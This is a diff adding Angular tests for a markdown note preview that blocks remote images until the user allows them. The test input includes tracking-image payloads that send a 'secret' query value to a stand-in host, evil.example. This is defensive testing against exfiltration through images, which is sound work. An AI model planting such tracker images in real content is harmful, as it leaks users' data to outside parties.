@@ -50,4 +50,38 @@ describe('MarkdownPreview', (): void => {
     expect(opened).toEqual(['Budget']);
     expect(bridge.openedLinks).toEqual(['https://onixlabs.io']);
   });
+
+  it('hides pictures from the internet until asked, and shows the note’s own', async (): Promise<void> => {
+    fixture.componentRef.setInput(
+      'body',
+      '![tracker](https://evil.example/?d=secret) ![own](data:image/png;base64,AAAA) <img src="https://evil.example/b">',
+    );
+    await fixture.whenStable();
+    const images: () => ReadonlyArray<string | null> = (): ReadonlyArray<string | null> =>
+      Array.from(queryByTestId(fixture, 'note-preview')?.querySelectorAll('img') ?? []).map(
+        (image: HTMLImageElement): string | null => image.getAttribute('src'),
+      );
+    expect(images()).toEqual([null, 'data:image/png;base64,AAAA', null]);
+    expect(queryByTestId(fixture, 'note-images-notice')?.textContent).toContain('2 pictures');
+
+    queryByTestId(fixture, 'show-note-images')?.click();
+    await fixture.whenStable();
+    expect(images()).toEqual([
+      'https://evil.example/?d=secret',
+      'data:image/png;base64,AAAA',
+      'https://evil.example/b',
+    ]);
+    expect(queryByTestId(fixture, 'note-images-notice')).toBeUndefined();
+  });
+
+  it('hides pictures again when it shows another note', async (): Promise<void> => {
+    fixture.componentRef.setInput('source', 'note-1');
+    fixture.componentRef.setInput('body', '![a](https://example.com/a.png)');
+    await fixture.whenStable();
+    queryByTestId(fixture, 'show-note-images')?.click();
+    await fixture.whenStable();
+    fixture.componentRef.setInput('source', 'note-2');
+    await fixture.whenStable();
+    expect(queryByTestId(fixture, 'note-images-notice')).not.toBeUndefined();
+  });
 });
